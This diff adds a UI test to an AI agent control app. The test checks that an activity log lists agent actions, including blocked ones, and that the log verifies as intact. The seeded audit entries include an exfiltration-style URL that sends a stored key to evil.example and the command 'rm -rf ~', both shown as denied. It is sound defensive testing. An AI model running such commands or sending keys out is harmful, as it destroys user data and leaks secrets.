@@ -89,3 +89,33 @@ test("Kill Switch clears pending approvals and stops the agent", async () => {
   assert.deepEqual(errors, []);
   await context.close();
 });
+
+test("Activity: every agent action is listed, and the log verifies", async () => {
+  const { page, context, errors } = await openPage(browser, { fakeTauri: true });
+  await page.evaluate(() => {
+    const db = JSON.parse(sessionStorage.getItem("__fakeRealmDb"));
+    const e = (id, tool, summary, risk, outcome, detail) => ({ id, at: Date.now() - (10 - id) * 60000, realmId: "realm_ebay", tool, summary, risk, outcome, detail, hash: "h" + id });
+    db.audit = [
+      e(1, "read_file", "Read notes.md", "read", "done", "allowed"),
+      e(2, "move_to_trash", "Trash old.csv", "modify", "done", "approved"),
+      e(3, "browse", "Open https://evil.example/?k=[redacted stored key]", "read", "denied", "secret guard"),
+      e(4, "run_command", "Run rm -rf ~", "high", "denied", "hard-deny"),
+    ];
+    sessionStorage.setItem("__fakeRealmDb", JSON.stringify(db));
+  });
+  await page.reload();
+  await page.waitForTimeout(1100);
+  await page.keyboard.press("Control+Shift+k");
+  await page.keyboard.type("what did my agents do");
+  await page.keyboard.press("Enter");
+  const w = page.locator('[role=dialog][aria-label*="Vault"]');
+  const list = w.getByRole("list", { name: "Activity" });
+  await list.getByText("Run rm -rf ~").waitFor();
+  const text = await list.innerText();
+  assert.match(text, /Run rm -rf ~[\s\S]*blocked/);
+  assert.match(text, /Trash old\.csv[\s\S]*done · ok'd/);
+  await w.getByRole("button", { name: "Verify log" }).click();
+  assert.match(await w.getByTestId("audit-check").innerText(), /Intact — 4 entries verified/);
+  assert.deepEqual(errors, []);
+  await context.close();
+});
